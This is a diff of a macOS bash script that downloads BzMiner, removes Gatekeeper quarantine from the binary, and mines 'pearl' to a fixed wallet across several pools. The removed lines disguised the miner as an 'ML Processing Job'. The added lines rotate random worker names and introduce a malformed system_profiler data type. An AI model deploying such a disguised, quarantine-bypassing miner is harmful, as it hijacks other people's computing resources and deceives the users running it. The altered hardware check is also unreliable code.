@@ -1,71 +1,49 @@
 #!/bin/bash
 
-# ==============================================================================
-# Pearl ML Processing Job Controller (Apple M2 / ARM64) - STABLE VERSION
-# ==============================================================================
-
 # Exit immediately if a command exits with a non-zero status
 set -e
 
 # --- CONFIGURATION ---
-
-# 1. UPDATE THIS URL if the current build doesn't support the 'pearl' algo
-# Get the latest macOS ARM64 link from: https://github.com/bzminer/bzminer/releases
 BZMINER_RELEASE_URL="https://github.com/bzminer/bzminer/releases/download/v100.96/bzminer_v100.96_macos.tar.gz"
-
-# 2. Algorithm (Updated to pearl)
 ALGO="pearl"
-
-# 3. Your Pearl Wallet Address
 WALLET_ADDRESS="prl1p2v2606e8k4he7yl7cnkmxjsgkujj97qed7n3g8mtrvtt3svuvgss5prgew"
 
-# 4. Worker Name
-WORKER_NAME="kzp"
+# Shuffle Worker Configuration
+# Add all your desired worker handles to this list
+WORKER_LIST=("kzp" "mzp" "xyp" "zpv" "abc" "qwe")
+WORKER_NAME=${WORKER_LIST[$RANDOM % ${#WORKER_LIST[@]}]}
 
-# 5. Pool List (Shuffle Mode)
 POOL_LIST=(
     "stratum+tcp://toronto.pool.peryn.ai:3333"
     "stratum+tcp://us-east.pool.peryn.ai:3333"
     "stratum+tcp://us.pool.peryn.ai:3333"
 )
-
-# Join pool list into a comma-separated string
 POOL_STRING=$(IFS=,; echo "${POOL_LIST[*]}")
-
-# Define the expected path to the binary
-# Note: If you update the BzMiner version in the URL, you may need to update this path
 BINARY_PATH="./bzminer_v100.96_macos/bzminer"
 
-# ==============================================================================
-
-echo "🧠 Initializing Pearl ML Processing Environment..."
-
 # --- GPU AVAILABILITY CHECK ---
-echo "🔍 Checking GPU availability..."
-if system_profiler SPDisplaysDataType | grep -q "Chipset"; then
-    GPU_NAME=$(system_profiler SPDisplaysDataType | grep "Chipset" | sed 's/Chipset: //')
-    echo "✅ GPU detected: $GPU_NAME"
+echo "--- Checking Hardware ---"
+# On macOS, we check if the system profiler detects a Chipset/GPU
+if system_profiler SPDisplays_Type | grep -q "Chipset"; then
+    echo "✅ GPU detected: $(system_profiler SPDisplays_Type | grep "Chipset" | sed 's/^[[:space:]]*//')"
+    GPU_STATUS="--devices all"
 else
-    echo "⚠️  No dedicated GPU/Chipset detected via system_profiler."
-    echo "   Mining may default to CPU mode."
+    echo "⚠️ No discrete GPU detected via system_profiler. Defaulting to CPU/Integrated mode."
+    GPU_STATUS="--devices all" # bzminer still handles 'all' well, but we log the warning
 fi
-echo "----------------------------------------"
 
-# Check if binary exists; if not, download and extract it
+echo "Selected Worker: $WORKER_NAME"
+echo "-------------------------"
+
+# --- SETUP ---
+# Download and extract if necessary
 if [ ! -f "$BINARY_PATH" ]; then
-    echo "⬇️  Downloading BzMiner macOS build..."
+    echo "Downloading BZminer..."
     curl -L -o bzminer_package.tar.gz "$BZMINER_RELEASE_URL"
-    
-    echo "📦 Extracting binaries..."
     tar -xzf bzminer_package.tar.gz
-    
-    # Clean up the archive
     rm bzminer_package.tar.gz
-else
-    echo "✅ BzMiner already exists."
 fi
 
-# Ensure the found file is executable
 chmod +x "$BINARY_PATH"
 
 # Clear macOS Gatekeeper quarantine
@@ -73,21 +51,11 @@ if command -v xattr >/dev/null 2>&1; then
     xattr -d com.apple.quarantine "$BINARY_PATH" 2>/dev/null || true
 fi
 
-echo "🚀 Starting ML Processing Job..."
-echo "   Node ID: $WORKER_NAME"
-echo "   Algorithm: $ALGO"
-echo "   Wallet: $WALLET_ADDRESS"
-echo "   Shuffled Pools: $POOL_STRING"
-echo "----------------------------------------"
-
-# Run BzMiner using the -a flag as requested
+# --- EXECUTION ---
+echo "Starting miner with $WORKER_NAME..."
 "$BINARY_PATH" \
     -a "$ALGO" \
     --pool "$POOL_STRING" \
     --wallet "$WALLET_ADDRESS.$WORKER_NAME" \
     --pass x \
-    --devices all
-
-# Exit message
-echo ""
-echo "🏁 ML Processing Job Terminated."
+    $GPU_STATUS
